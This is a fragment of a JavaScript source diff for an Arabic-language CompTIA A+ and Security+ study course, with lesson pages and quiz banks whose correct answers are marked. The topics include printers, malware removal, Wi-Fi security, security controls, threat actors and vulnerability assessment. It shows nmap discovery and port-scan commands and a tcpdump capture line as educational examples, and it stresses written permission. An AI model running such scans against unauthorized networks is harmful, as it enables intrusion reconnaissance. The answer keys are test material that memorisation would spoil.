+${fig('dc','مركز بيانات: هنا تعيش "السحابة" فعلياً')}`,q:['تريد تجربة برنامج مشبوه بأمان على حاسوبك. ما الأنسب؟',['تشغيله مباشرة على ويندوز','داخل آلة افتراضية معزولة مع Snapshot','إرساله لصديق'],1,'الآلة الافتراضية بيئة معزولة يمكن إرجاعها.']},
+{h:'الطابعات',b:`${figs(['laser','طابعة ليزر مكتبية'],['inkjet','طابعة نفث حبر'])}
+<p><b>طابعة الليزر<\/b> تمر بسبع مراحل تُسأل عنها كثيراً:<\/p>
+${steps(['<b>المعالجة Processing:<\/b> تكوين صورة الصفحة في الذاكرة','<b>الشحن Charging:<\/b> شحن الأسطوانة بشحنة سالبة','<b>التعريض Exposing:<\/b> الليزر يرسم الصورة بإزالة الشحنة','<b>التحميض Developing:<\/b> الحبر Toner يلتصق بالمناطق المرسومة','<b>النقل Transferring:<\/b> نقل الحبر إلى الورقة','<b>الصهر Fusing:<\/b> الحرارة والضغط تثبت الحبر','<b>التنظيف Cleaning:<\/b> تنظيف الأسطوانة للصفحة التالية'])}
+<p>أنواع أخرى: <b>نفث الحبر Inkjet<\/b> للصور، <b>الحرارية Thermal<\/b> للإيصالات، و<b>النقطية Impact<\/b> للفواتير متعددة النسخ.<\/p>
+${warn('الطابعات الشبكية أجهزة كمبيوتر كاملة: لها ذاكرة وقرص يحفظ نسخاً من المستندات، وواجهة ويب بكلمة مرور افتراضية. كثير من الاختراقات بدأت من طابعة منسية.')}`,q:['ورقة تخرج من طابعة الليزر والحبر يمسح بالإصبع. أي مرحلة فشلت؟',['الشحن','الصهر Fusing','المعالجة'],1,'وحدة الصهر هي التي تثبت الحبر بالحرارة.']}
+],
+bank:[
+['أي نطاق من هذه عناوين خاصة Private؟',['8.8.8.0/24','192.168.0.0/16','1.1.1.0/24','200.10.0.0/16'],1,'192.168/16 و 10/8 و 172.16/12.'],
+{t:'in',q:'ما بداية عنوان APIPA الذي يعطيه ويندوز لنفسه عند فشل DHCP؟',a:['169.254','169.254.x.x','169.254.0.0'],ph:'مثل 10.0',e:'169.254.x.x.'},
+['أي منفذ يستخدمه RDP؟',['22','445','3389','8080'],2,'RDP على 3389.'],
+['أي بروتوكول يرسل كلمة المرور نصاً واضحاً ويجب استبداله بـ SSH؟',['HTTPS','Telnet','SFTP','TLS'],1,'Telnet على المنفذ 23 غير مشفّر.'],
+['المنفذ 445 يخص:',['DNS','SMB لمشاركة ملفات ويندوز','البريد','الويب'],1,'هجوم WannaCry انتشر عبر ثغرة في SMB.'],
+['ما الجهاز الذي يرسل البيانات بين الشبكات المختلفة حسب عنوان IP؟',['Switch','Router','Hub','Repeater'],1,'Router يوجّه بين الشبكات، و Switch داخل الشبكة نفسها.'],
+['أي Hypervisor يعمل مباشرة على العتاد؟',['VirtualBox','Type 1 مثل ESXi','Type 2','متصفح الويب'],1,'Bare-metal = Type 1.'],
+['Gmail و Office 365 أمثلة على:',['IaaS','PaaS','SaaS','On-premises'],2,'برنامج جاهز تستخدمه عبر المتصفح.'],
+{t:'ord',q:'رتّب مراحل طباعة الليزر:',o:['المعالجة','الشحن','التعريض','التحميض','النقل','الصهر','التنظيف'],e:'Processing, Charging, Exposing, Developing, Transferring, Fusing, Cleaning.'},
+{t:'tf',q:'عند الوصول لمجلد عبر الشبكة تُطبَّق الصلاحية الأكثر تقييداً بين Share و NTFS.',a:true,e:'هذه قاعدة يُسأل عنها كثيراً.'},
+['ما وظيفة أداة Cable tester؟',['قطع الكابلات','فحص توصيل أسلاك الكابل','قياس سرعة الإنترنت','تشفير الشبكة'],1,'تكشف الأسلاك المقطوعة أو المعكوسة.'],
+{sc:1,q:'اختبار اختراق لشركة: وجدت طابعة شبكية بواجهة ويب تفتح باسم admin وكلمة مرور فارغة. لماذا هذا خطير؟',o:['ليس خطيراً، إنها طابعة','قد يحتوي قرصها على نسخ مستندات، وقد تكون نقطة دخول للشبكة','الطابعات لا تتصل بالشبكة'],a:1,e:'أجهزة IoT والطابعات بكلمات مرور افتراضية أهداف سهلة.'},
+['أي أمر يربط مجلداً مشتركاً بحرف قرص في ويندوز؟',['net use','ipconfig','ping','dir'],0,'net use Z: \\\\server\\share.'],
+['ما الذي يحتاجه المستخدم إذا ظهر له 169.254.x.x؟',['إعادة تثبيت ويندوز','التحقق من الاتصال بخادم DHCP ثم ipconfig /renew','شراء حاسوب','تغيير كلمة المرور'],1,'المشكلة في الحصول على عنوان.']
+]},
+
+{id:'aplus-sec',t:'استراتيجيات الأمن في A+',sub:'الأمن المادي، البرمجيات الخبيثة وخطوات إزالتها، أمن اللاسلكي، سياسات الحسابات، وأساسيات لينكس في A+.',vids:V('aplus',[49,55],'A+ الحلقة'),
+pages:[
+{h:'الأمن المادي أولاً',b:`<p>إذا وصل المهاجم إلى الجهاز بيده، تسقط أغلب الحمايات البرمجية. لذلك نبدأ بالأمن المادي:<\/p>
+${figs(['cctv','كاميرات مراقبة CCTV'],['mantrap','بوابة دخول مزدوجة (Mantrap) في مركز بيانات'])}
+<ul><li><b>الأقفال وبطاقات الدخول<\/b> والحراس وسجل الزوار.<\/li><li><b>Mantrap / Access control vestibule:<\/b> غرفة ببابين لا يُفتح الثاني حتى يُغلق الأول، يمنع <b>الدخول خلف شخص مصرّح (Tailgating)<\/b>.<\/li><li><b>قفل الكابل Cable lock<\/b> للحواسيب المحمولة، و<b>فلتر الخصوصية<\/b> على الشاشة ضد <b>استراق النظر (Shoulder surfing)<\/b>.<\/li><li><b>قفل الشاشة<\/b> عند مغادرة المكتب: <span class="kbd">Win<\/span> + <span class="kbd">L<\/span>.<\/li><\/ul>`,q:['موظف يفتح الباب بالبطاقة ويدخل خلفه شخص غريب دون بطاقة. ما اسم هذا الأسلوب؟',['Phishing','Tailgating','Spoofing'],1,'التسلل خلف شخص مصرّح له.']},
+{h:'البرمجيات الخبيثة وعلاماتها',b:`${cmp(['النوع','ماذا يفعل'],[['فيروس Virus','يلتصق بملف ويحتاج من يشغّله لينتشر'],['دودة Worm','تنتشر وحدها عبر الشبكة دون تدخل'],['حصان طروادة Trojan','يتنكر في برنامج مفيد ويفتح باباً للمهاجم'],['فدية Ransomware','يشفّر الملفات ويطلب فدية'],['تجسس Spyware / Keylogger','يراقبك ويسجل ما تكتبه'],['Rootkit','يختبئ في عمق النظام ويخفي نفسه عن الأدوات'],['Cryptominer','يستغل معالجك لتعدين العملات']])}
+<p><b>علامات الإصابة:<\/b> بطء مفاجئ، نوافذ منبثقة، صفحة رئيسية تغيرت في المتصفح، ملفات بامتدادات غريبة، مضاد فيروسات تعطل وحده، اتصالات شبكة غير مفهومة.<\/p>`},
+{h:'خطوات إزالة البرمجيات الخبيثة',b:`<p>منهجية CompTIA الرسمية، ويُسأل عن ترتيبها:<\/p>
+${steps(['<b>حدد الأعراض<\/b> وتحقق أنها برمجية خبيثة فعلاً.','<b>اعزل الجهاز (Quarantine):<\/b> افصله عن الشبكة.','<b>عطّل System Restore<\/b> في ويندوز حتى لا تُحفظ نسخة مصابة.','<b>عالج الإصابة:<\/b> حدّث مضاد الفيروسات وافحص (من الوضع الآمن أو بيئة إقلاع خارجية).','<b>جدول الفحوصات والتحديثات<\/b> التلقائية.','<b>فعّل System Restore<\/b> من جديد وأنشئ نقطة استعادة نظيفة.','<b>ثقّف المستخدم<\/b> حتى لا يتكرر الأمر.'])}
+${tip('في الإصابات الخطيرة مثل Rootkit، الحل الأضمن هو مسح القرص وإعادة التثبيت من صورة نظيفة.')}`,q:['ما الخطوة مباشرة بعد التأكد من وجود برمجية خبيثة؟',['إعادة التشغيل','عزل الجهاز عن الشبكة','تثقيف المستخدم'],1,'العزل يمنع الانتشار لبقية الأجهزة.']},
+{h:'أمن الشبكات اللاسلكية',b:`${cmp(['المعيار','الحالة'],[['WEP','مكسور تماماً، يُخترق في دقائق'],['WPA','قديم وضعيف'],['WPA2 (AES)','مقبول مع كلمة مرور قوية'],['WPA3','الأحدث والأقوى، يقاوم تخمين كلمة المرور دون اتصال']])}
+<ul><li>غيّر <b>كلمة مرور لوحة تحكم الراوتر<\/b> الافتراضية فوراً.<\/li><li>عطّل <b>WPS<\/b>؛ رمز PIN الخاص به يُخمَّن بسهولة.<\/li><li>حدّث البرنامج الثابت Firmware للراوتر.<\/li><li>اجعل للضيوف شبكة منفصلة Guest network.<\/li><\/ul>
+${note('إخفاء اسم الشبكة SSID وتصفية عناوين MAC لا تعتبر حماية حقيقية: الاسم يظهر في الحزم، وعنوان MAC يمكن تزويره بسهولة.')}`,q:['أي معيار لاسلكي يجب ألا تستخدمه أبداً؟',['WPA3','WPA2','WEP'],2,'WEP مكسور منذ سنوات.']},
+{h:'سياسات الحسابات وكلمات المرور',b:`<ul><li><b>طول كلمة المرور<\/b> أهم من تعقيدها: عبارة من 4 كلمات عشوائية أقوى من <code>P@ss1<\/code>.<\/li><li><b>قفل الحساب Account lockout<\/b> بعد عدد محاولات فاشلة يوقف التخمين.<\/li><li><b>تعطيل حساب Guest<\/b> وإعادة تسمية حساب المسؤول الافتراضي.<\/li><li><b>المصادقة متعددة العوامل MFA<\/b> تمنع أغلب سرقات الحسابات حتى لو تسربت كلمة المرور.<\/li><li><b>إتلاف البيانات<\/b> عند التخلص من الأجهزة (رأيت الطرق في وحدة التخزين).<\/li><\/ul>
+${figs(['token','مفتاح أمان مادي Security token'],['finger','قارئ بصمة'])}`},
+{h:'لينكس في A+',b:`<p>تنتهي دورة A+ بمقدمة في لينكس، وستتعمق فيه في الحلقة القادمة. أهم ما يُسأل عنه:<\/p>
+${cmp(['الأمر','الوظيفة'],[['<code>ls<\/code>','عرض الملفات'],['<code>pwd<\/code>','أين أنا؟'],['<code>sudo<\/code>','تنفيذ أمر بصلاحيات الجذر root'],['<code>chmod<\/code> / <code>chown<\/code>','تغيير الصلاحيات والمالك'],['<code>apt<\/code> / <code>dnf<\/code>','تثبيت البرامج'],['<code>grep<\/code>','البحث داخل النصوص'],['<code>ps<\/code> / <code>top<\/code>','العمليات الجارية'],['<code>ip a<\/code>','إعدادات الشبكة (بديل ifconfig)']])}
+${fig('cli','طرفية لينكس Bash')}`}
+],
+bank:[
+['ما الهدف من الـ Mantrap في مراكز البيانات؟',['تبريد الخوادم','منع التسلل خلف شخص مصرّح Tailgating','تسريع الدخول','حفظ النسخ الاحتياطية'],1,'بابان لا يُفتحان معاً.'],
+['شخص يقف خلفك في المقهى ويقرأ كلمة مرورك وأنت تكتبها. هذا:',['Shoulder surfing','Phishing','DDoS','Tailgating'],0,'استراق النظر، ويقاومه فلتر الخصوصية.'],
+['أي برمجية خبيثة تنتشر وحدها عبر الشبكة دون تدخل المستخدم؟',['Virus','Worm','Trojan','Adware'],1,'الدودة لا تحتاج من يشغّلها.'],
+['برنامج "مجاني لتسريع الحاسوب" فتح باباً خلفياً للمهاجم. ما نوعه؟',['Worm','Trojan','Rootkit فقط','Ransomware'],1,'حصان طروادة يتنكر في برنامج مفيد.'],
+{t:'ord',q:'رتّب خطوات إزالة البرمجيات الخبيثة حسب CompTIA:',o:['حدد الأعراض','اعزل الجهاز','عطّل System Restore','عالج الإصابة','جدول الفحوص والتحديثات','فعّل System Restore وأنشئ نقطة استعادة','ثقّف المستخدم'],e:'سبع خطوات ثابتة.'},
+{t:'tf',q:'إخفاء اسم الشبكة اللاسلكية SSID يحميها من المخترقين.',a:false,e:'الاسم يظهر في حزم الاتصال، وهو "أمن بالإخفاء" فقط.'},
+['لماذا يُعطَّل System Restore أثناء إزالة البرمجية الخبيثة؟',['لتسريع الفحص','حتى لا تُحفظ نقاط استعادة مصابة يعود منها البرنامج','لأنه يحذف الفيروس','لا يُعطَّل أبداً'],1,'بعد التنظيف نفعّله وننشئ نقطة نظيفة.'],
+['أي ميزة في الراوتر يجب تعطيلها لأن رمزها يُخمَّن بسهولة؟',['WPA3','WPS','DHCP','NAT'],1,'WPS PIN ضعيف أمام التخمين.'],
+{t:'in',q:'أي أمر لينكس ينفذ أمراً بصلاحيات root؟',a:['sudo'],ph:'اسم الأمر',e:'sudo = superuser do.'},
+['ما الذي يوقف هجمات تخمين كلمات المرور على الحسابات المحلية؟',['إطالة وقت الشاشة','قفل الحساب بعد عدد محاولات فاشلة','خلفية جديدة','مشاركة الملفات'],1,'Account lockout policy.'],
+{sc:1,q:'موظف يغادر مكتبه للغداء ويترك الحاسوب مفتوحاً على بريد الشركة. ما أبسط إجراء كان يجب فعله؟',o:['إطفاء الشاشة فقط','قفل الجهاز بـ Win+L','إعادة التشغيل','لا شيء'],a:1,e:'قفل الشاشة عادة أمنية بسيطة وفعالة.'},
+['أي برمجية تخفي نفسها في عمق النظام عن أدوات الفحص؟',['Adware','Rootkit','Worm','Spam'],1,'Rootkit يعدّل النظام ليخفي وجوده.']
+]}
+];
+// ================= أساسيات الأمن السيبراني: وحدات Security+ =================
+const SVG_DMZ=`<svg viewBox="0 0 360 160" xmlns="http://www.w3.org/2000/svg" font-size="11" text-anchor="middle">
+<rect x="6" y="70" width="70" height="60" rx="10" fill="#e94f64"/><text x="41" y="98" fill="#fff" font-weight="700">Internet<\/text><text x="41" y="114" fill="#fff" font-size="9">الإنترنت<\/text>
+<rect x="100" y="80" width="22" height="40" rx="4" fill="#ff8a3d"/><text x="111" y="140" font-size="9">FW1<\/text>
+<rect x="140" y="20" width="90" height="70" rx="10" fill="#ffd166"/><text x="185" y="44" font-weight="700">DMZ<\/text><text x="185" y="60" font-size="9">Web / Mail<\/text><text x="185" y="74" font-size="9">المنطقة المعزولة<\/text>
+<rect x="248" y="80" width="22" height="40" rx="4" fill="#ff8a3d"/><text x="259" y="140" font-size="9">FW2<\/text>
+<rect x="286" y="60" width="68" height="80" rx="10" fill="#17b890"/><text x="320" y="92" fill="#fff" font-weight="700">LAN<\/text><text x="320" y="108" fill="#fff" font-size="9">الشبكة الداخلية<\/text>
+<path d="M76 100 H100 M122 100 H140 M230 55 L248 95 M270 100 H286" stroke="#55716d" stroke-width="3" fill="none"/>
+<\/svg>`;
+const SVG_SIGN=`<svg viewBox="0 0 360 170" xmlns="http://www.w3.org/2000/svg" font-size="11" text-anchor="middle">
+<defs><marker id="a2" markerWidth="8" markerHeight="8" refX="6" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8z" fill="#55716d"/><\/marker><\/defs>
+<rect x="270" y="10" width="84" height="40" rx="8" fill="#4c8dff"/><text x="312" y="34" fill="#fff">الرسالة<\/text>
+<rect x="150" y="10" width="90" height="40" rx="8" fill="#7a5cff"/><text x="195" y="28" fill="#fff">Hash<\/text><text x="195" y="42" fill="#fff" font-size="9">SHA-256<\/text>
+<rect x="10" y="10" width="110" height="40" rx="8" fill="#e94f64"/><text x="65" y="28" fill="#fff">تشفير بالمفتاح<\/text><text x="65" y="42" fill="#fff" font-size="9">الخاص للمرسل<\/text>
+<path d="M268 30 H246" stroke="#55716d" stroke-width="3" marker-end="url(#a2)"/><path d="M148 30 H126" stroke="#55716d" stroke-width="3" marker-end="url(#a2)"/>
+<rect x="10" y="80" width="110" height="36" rx="8" fill="#ffd166"/><text x="65" y="102" font-weight="700">التوقيع الرقمي<\/text>
+<path d="M65 52 V76" stroke="#55716d" stroke-width="3" marker-end="url(#a2)"/>
+<text x="190" y="140" fill="#55716d" font-size="10">المستقبل يفك التوقيع بالمفتاح العام للمرسل ويقارن الهاش<\/text>
+<text x="190" y="158" fill="#55716d" font-size="10">تطابق = الرسالة سليمة ومن المرسل نفسه (سلامة + عدم إنكار)<\/text>
+<\/svg>`;
+
+MODS['cyber-basics'].push(
+{id:'roles',t:'أدوار الأمن والضوابط والجهات المهددة',sub:'من يحمي ماذا، أنواع الضوابط الأمنية، من هم المهاجمون ودوافعهم، ومصادر استخبارات التهديدات.',vids:V('secplus',[2,3],'Security+ الحلقة'),
+pages:[
+{h:'من يعمل في الأمن؟',b:`<p>الأمن ليس شخصاً واحداً بل فريق بأدوار مختلفة:<\/p>
+${cmp(['الدور','المهمة'],[['CISO','المدير التنفيذي لأمن المعلومات؛ يضع الاستراتيجية ويقدم التقارير للإدارة العليا'],['محلل SOC','يراقب التنبيهات على مدار الساعة ويفرز الحوادث'],['مختبر اختراق','يهاجم الأنظمة بإذن ليكشف الثغرات قبل المهاجم الحقيقي'],['مهندس أمن','يصمم ويركّب الجدران النارية وأنظمة الحماية'],['مستجيب الحوادث','يتعامل مع الاختراق عند وقوعه ويحتويه']])}
+<p><b>الفريق الأحمر Red Team<\/b> يهاجم، و<b>الأزرق Blue Team<\/b> يدافع، و<b>البنفسجي Purple<\/b> يجمعهما ليتعلم كل طرف من الآخر.<\/p>
+<p>أطر عمل معروفة ترشد المؤسسات: <b>NIST CSF<\/b> بوظائفه الخمس <b>Identify, Protect, Detect, Respond, Recover<\/b>، و<b>ISO 27001<\/b>.<\/p>`},
+{h:'الضوابط الأمنية: الفئات',b:`<p>كل إجراء حماية يسمى <b>ضابطاً (Control)<\/b>. نصنّفه أولاً حسب <b>طريقة التنفيذ<\/b>:<\/p>
+<div class="tri"><div><b>تقني Technical<\/b><small>تنفذه الأنظمة<\/small><p>جدار ناري، تشفير، مضاد فيروسات، MFA.<\/p><\/div><div><b>إداري Managerial<\/b><small>سياسات وقرارات<\/small><p>تقييم المخاطر، سياسة كلمات المرور، فحص الموردين.<\/p><\/div><div><b>تشغيلي Operational<\/b><small>ينفذه الناس<\/small><p>التدريب على التوعية، حراسة، إجراءات النسخ الاحتياطي.<\/p><\/div><div><b>مادي Physical<\/b><small>في العالم الحقيقي<\/small><p>أقفال، سياج، كاميرات، حراس.<\/p><\/div><\/div>`},
+{h:'الضوابط الأمنية: الأنواع',b:`<p>ثم نصنّفه حسب <b>الوظيفة<\/b>، أي متى يعمل بالنسبة للهجوم:<\/p>
+${cmp(['النوع','متى يعمل','مثال'],[['وقائي Preventive','قبل الهجوم ليمنعه','جدار ناري، قفل، MFA'],['كاشف Detective','أثناء/بعد الهجوم ليكشفه','IDS، كاميرا، مراجعة السجلات'],['تصحيحي Corrective','بعد الهجوم ليصلح','استرجاع نسخة احتياطية، ترقيع ثغرة'],['ردعي Deterrent','قبل الهجوم ليثني المهاجم','لافتة "المكان مراقب"، رسالة تحذير عند الدخول'],['تعويضي Compensating','بديل عندما يتعذر الضابط الأصلي','عزل جهاز قديم لا يمكن تحديثه في شبكة منفصلة'],['توجيهي Directive','يوجّه السلوك','سياسة الاستخدام المقبول']])}
+${tip('الكاميرا الظاهرة تؤدي عملين: <b>ردعية<\/b> لأن اللص يراها، و<b>كاشفة<\/b> لأنها تسجل.')}`,q:['جهاز طبي قديم لا يمكن تحديثه، فوضعته الشركة في شبكة معزولة. ما نوع هذا الضابط؟',['وقائي','تعويضي','ردعي'],1,'بديل يعوض عن غياب الترقيع.']},
+{h:'من هم المهاجمون؟',b:`${cmp(['الجهة','الدافع','المهارة والموارد'],[['هواة Script Kiddies','الفضول والشهرة','منخفضة؛ يستخدمون أدوات جاهزة'],['ناشطون Hacktivists','قضية سياسية أو اجتماعية','متوسطة؛ تشويه مواقع وتسريب'],['الجريمة المنظمة','المال','عالية؛ فدية واحتيال'],['الدول APT','التجسس والتخريب','عالية جداً وصبر طويل'],['التهديد الداخلي Insider','الانتقام أو المال أو الإهمال','لديه وصول مشروع أصلاً'],['تقنية الظل Shadow IT','موظف يستخدم خدمات دون موافقة','غير خبيث لكنه يفتح ثغرات']])}
+<p><b>APT (Advanced Persistent Threat):<\/b> مهاجم متقدم يبقى داخل الشبكة شهوراً دون أن يُكتشف.<\/p>
+<p><b>نواقل الهجوم (Attack vectors):<\/b> البريد، الويب، USB، الشبكة اللاسلكية، سلسلة التوريد (Supply chain)، الوصول المادي.<\/p>`,q:['موظف ساخط سرق قاعدة العملاء قبل استقالته. أي جهة تهديد؟',['APT','تهديد داخلي Insider','Hacktivist'],1,'لديه صلاحيات مشروعة استخدمها بشكل خبيث.']},
+{h:'استخبارات التهديدات',b:`<p><b>Threat Intelligence<\/b> معلومات عن المهاجمين وأساليبهم تساعدك أن تستعد قبل الهجوم.<\/p>
+<ul><li><b>المصادر المفتوحة OSINT:<\/b> تقارير الشركات الأمنية، قواعد CVE، منتديات.<\/li><li><b>مؤشرات الاختراق IoC:<\/b> عناوين IP خبيثة، بصمات Hash لملفات، نطاقات مشبوهة.<\/li><li><b>مشاركة المعلومات:<\/b> عبر صيغ مثل <b>STIX<\/b> وبروتوكول <b>TAXII<\/b>.<\/li><li><b>الويب المظلم Dark web:<\/b> حيث تُباع البيانات المسربة، وتراقبه الشركات لتعرف إن تسرّبت بياناتها.<\/li><li><b>MITRE ATT&amp;CK:<\/b> قاموس عالمي لتكتيكات وتقنيات المهاجمين.<\/li><\/ul>`}
+],
+bank:[
+['جدار الحماية الناري مثال على ضابط:',['تقني وقائي','مادي كاشف','إداري تصحيحي','تشغيلي ردعي'],0,'تنفذه التقنية ويمنع قبل الحدوث.'],
+['كاميرا المراقبة التي تسجل الحادثة تعد ضابطاً:',['وقائياً','كاشفاً','تصحيحياً','تعويضياً'],1,'تكشف وتسجل ما حدث.'],
+['استرجاع الملفات من نسخة احتياطية بعد هجوم فدية ضابط:',['ردعي','تصحيحي','وقائي','توجيهي'],1,'يصلح الضرر بعد وقوعه.'],
+['تدريب الموظفين على كشف رسائل التصيد ضابط:',['تقني','تشغيلي','مادي'],1,'ينفذه الناس.'],
+['سياسة تقييم المخاطر السنوية ضابط:',['إداري Managerial','مادي','تقني'],0,'قرار وإدارة.'],
+{t:'tf',q:'لافتة "هذا المكان مراقب بالكاميرات" ضابط ردعي حتى لو لم توجد كاميرات.',a:true,e:'الردع يعمل على نفسية المهاجم.'},
+['أي جهة تهديد تملك أكبر موارد وأطول نفس؟',['Script kiddie','APT مدعوم من دولة','Hacktivist','موظف مهمل'],1,'Advanced Persistent Threat.'],
+['مجموعة تخترق موقع وزارة لنشر رسالة سياسية:',['Hacktivists','Organized crime','Insider','Shadow IT'],0,'الدافع قضية وليس المال.'],
+['موظف يرفع ملفات الشركة على حساب Google Drive شخصي دون إذن. هذا:',['APT','Shadow IT','DDoS','Worm'],1,'استخدام خدمات غير معتمدة.'],
+{t:'in',q:'ما اسم القاموس العالمي من MITRE لتكتيكات المهاجمين؟ (اسم الإطار فقط)',a:['att&ck','attack','mitre att&ck','mitre attack'],ph:'ATT...',e:'MITRE ATT&CK.'},
+['ما المقصود بمؤشر الاختراق IoC؟',['شهادة أمنية','دليل تقني مثل IP أو Hash يدل على نشاط خبيث','نوع من الجدران النارية','كلمة مرور'],1,'Indicator of Compromise.'],
+['وظائف NIST CSF الخمس تبدأ بـ:',['Protect','Identify','Recover','Detect'],1,'Identify, Protect, Detect, Respond, Recover.'],
+{t:'ord',q:'رتّب وظائف إطار NIST CSF:',o:['Identify','Protect','Detect','Respond','Recover'],e:'تعرّف، احمِ، اكتشف، استجب، تعافَ.'},
+['من يضع استراتيجية الأمن ويقدم تقاريره للإدارة العليا؟',['محلل SOC','CISO','مختبر الاختراق'],1,'Chief Information Security Officer.']
+]},
+
+{id:'assess',t:'التقييم الأمني وفحص الثغرات',sub:'الاستطلاع، فحص الشبكة، فحص الثغرات و CVE و CVSS، اعتراض الحركة، اختبار الاختراق ومراحله.',vids:V('secplus',[4,10],'Security+ الحلقة'),
+pages:[
+{h:'لماذا نقيّم أنفسنا؟',b:`<p>أفضل طريقة لمعرفة ضعفك هي أن تبحث عنه قبل المهاجم. أنواع التقييم من الأخف للأعمق:<\/p>
+${flow(['مراجعة الإعدادات','فحص الثغرات','اختبار الاختراق','الفريق الأحمر'],2)}
+<p><b>فحص الثغرات (Vulnerability Scan):<\/b> آلي، يبحث عن ثغرات معروفة ويعطي تقريراً. <b>اختبار الاختراق (Penetration Test):<\/b> بشري، يستغل الثغرات فعلاً ليثبت تأثيرها.<\/p>
+${warn('أي فحص أو اختبار يحتاج <b>إذناً كتابياً<\/b> ونطاقاً محدداً (Scope) وقواعد اشتباك (Rules of Engagement). دونها هو جريمة.')}`},
+{h:'الاستطلاع واكتشاف الأجهزة',b:`<p><b>الاستطلاع السلبي Passive:<\/b> جمع معلومات دون لمس الهدف (بحث Google، سجلات DNS العامة، LinkedIn). <b>الاستطلاع النشط Active:<\/b> التفاعل مع الهدف مباشرة مثل فحص المنافذ.<\/p>
+${cmp(['الأداة','الاستخدام'],[['<code>ping<\/code> / <code>arp -a<\/code>','هل الجهاز حي؟ ومن جيراني في الشبكة؟'],['<code>nmap -sn 192.168.1.0/24<\/code>','اكتشاف كل الأجهزة الحية في الشبكة'],['<code>nmap -sV -p- target<\/code>','كل المنافذ المفتوحة وإصدارات الخدمات'],['<code>tracert<\/code> / <code>traceroute<\/code>','المسار إلى الهدف'],['<code>nslookup<\/code> / <code>dig<\/code>','استعلامات DNS'],['<code>netstat<\/code> / <code>ss<\/code>','الاتصالات على جهازك']])}
+<p>نتيجة Nmap لكل منفذ: <b>open<\/b> (خدمة تستمع)، <b>closed<\/b> (لا خدمة)، <b>filtered<\/b> (جدار ناري يحجب الرد).<\/p>`,q:['نتيجة Nmap تقول عن منفذ إنه filtered. ماذا يعني؟',['الخدمة تعمل','جدار ناري يمنع الحصول على رد','المنفذ غير موجود'],1,'الحزم تُسقط فلا نعرف حالته.']},
+{h:'فحص الثغرات و CVE و CVSS',b:`<p>ماسحات مثل <b>Nessus<\/b> و<b>OpenVAS<\/b> تقارن ما تجده بقاعدة ثغرات معروفة.<\/p>
+<ul><li><b>CVE:<\/b> رقم تعريف عالمي لكل ثغرة، مثل <code>CVE-2021-44228<\/code> (ثغرة Log4Shell).<\/li><li><b>CVSS:<\/b> درجة خطورة من 0 إلى 10. فوق 9 = حرجة Critical.<\/li><\/ul>
+${cmp(['','فحص بدون صلاحيات Non-credentialed','فحص بصلاحيات Credentialed'],[['يرى','ما يراه المهاجم من الخارج','الإعدادات والبرامج من الداخل'],['الدقة','نتائج أقل، إيجابيات كاذبة أكثر','أدق وأشمل']])}
+<p><b>إيجابي كاذب False positive:<\/b> الماسح يقول هناك ثغرة وهي غير موجودة. <b>سلبي كاذب False negative:<\/b> ثغرة موجودة لم يرها الماسح، وهو الأخطر.<\/p>`,q:['أي خطأ في الماسح هو الأخطر؟',['إيجابي كاذب','سلبي كاذب'],1,'لأنك تظن أنك آمن وأنت مكشوف.']},
+{h:'اعتراض الحركة وتحليلها',b:`<p><b>Wireshark<\/b> و<b>tcpdump<\/b> يلتقطان الحزم المارة في الشبكة. في مختبر Security+ ترى كيف تظهر كلمات المرور واضحة في بروتوكولات غير مشفرة مثل HTTP و FTP و Telnet.<\/p>
+<pre dir="ltr"><code>tcpdump -i eth0 port 80 -w capture.pcap<\/code><\/pre>
+<p>فلاتر Wireshark شائعة: <code>http<\/code>، <code>ip.addr == 10.0.0.5<\/code>، <code>tcp.port == 22<\/code>، <code>dns<\/code>.<\/p>
+${tip('هذا سبب أن تُشفَّر كل الخدمات: HTTPS بدل HTTP، SSH بدل Telnet، SFTP بدل FTP.')}`},
+{h:'اختبار الاختراق: المراحل والأنواع',b:`${steps(['<b>التخطيط والاتفاق:<\/b> النطاق، الإذن، قواعد الاشتباك.','<b>الاستطلاع:<\/b> جمع المعلومات.','<b>الفحص:<\/b> المنافذ والخدمات والثغرات.','<b>الاستغلال:<\/b> الحصول على وصول أولي.','<b>ما بعد الاستغلال:<\/b> رفع الصلاحيات، الحركة الجانبية Lateral movement، الاستمرارية.','<b>التنظيف والتقرير:<\/b> إزالة الأدوات وكتابة تقرير بالحلول.'])}
+${cmp(['النوع','ماذا يعرف المختبر'],[['صندوق أسود Black box / Unknown','لا شيء، مثل مهاجم خارجي'],['صندوق رمادي Gray box / Partially known','بعض المعلومات مثل حساب مستخدم عادي'],['صندوق أبيض White box / Known','كل شيء: الكود والمخططات']])}
+<p>و<b>برامج مكافآت الثغرات Bug Bounty<\/b> تدفع لمن يكتشف ثغرة ويبلّغ عنها بمسؤولية.<\/p>`,q:['مختبر لم يُعطَ أي معلومة عن الشركة سوى اسمها. أي نوع اختبار؟',['White box','Gray box','Black box'],2,'يحاكي مهاجماً خارجياً.']}
+],
+bank:[
+['الفرق الأساسي بين فحص الثغرات واختبار الاختراق؟',['لا فرق','الفحص يكتشف آلياً، والاختبار يستغل الثغرات فعلاً لإثبات أثرها','الاختبار أرخص دائماً','الفحص غير قانوني'],1,'الاختبار أعمق ويثبت التأثير.'],
+{t:'in',q:'أكمل أمر Nmap لاكتشاف الأجهزة الحية بلا فحص منافذ: nmap ___ 192.168.1.0/24',a:['-sn'],ph:'-s?',e:'-sn = Ping scan.'},
+['البحث في LinkedIn عن موظفي الشركة الهدف هو:',['استطلاع نشط','استطلاع سلبي','استغلال','DDoS'],1,'لا تلمس أنظمة الهدف.'],
+['ما معنى CVE-2021-44228؟',['اسم فيروس','رقم تعريف عالمي لثغرة محددة','درجة خطورة','برنامج فحص'],1,'Common Vulnerabilities and Exposures.'],
+['درجة CVSS قدرها 9.8 تعني:',['منخفضة','متوسطة','حرجة','لا خطر'],2,'9.0 فأعلى Critical.'],
+['أي فحص يعطي نتائج أدق عن البرامج المثبتة والتحديثات الناقصة؟',['Credentialed scan','Non-credentialed scan'],0,'يدخل الأجهزة بحساب فيرى من الداخل.'],
+{t:'tf',q:'يجوز فحص شبكة جارك لتكتشف ثغراتها ما دمت لن تؤذيه.',a:false,e:'أي فحص دون إذن كتابي غير قانوني.'},
+['أداة لالتقاط الحزم وتحليلها بواجهة رسومية؟',['Nessus','Wireshark','John','Hydra'],1,'tcpdump هو نظيرها في سطر الأوامر.'],
+['لماذا يرى Wireshark كلمة المرور في اتصال FTP؟',['لأن FTP ينقل البيانات دون تشفير','لأن Wireshark يكسر التشفير','لأن كلمة المرور قصيرة'],0,'استخدم SFTP أو FTPS.'],
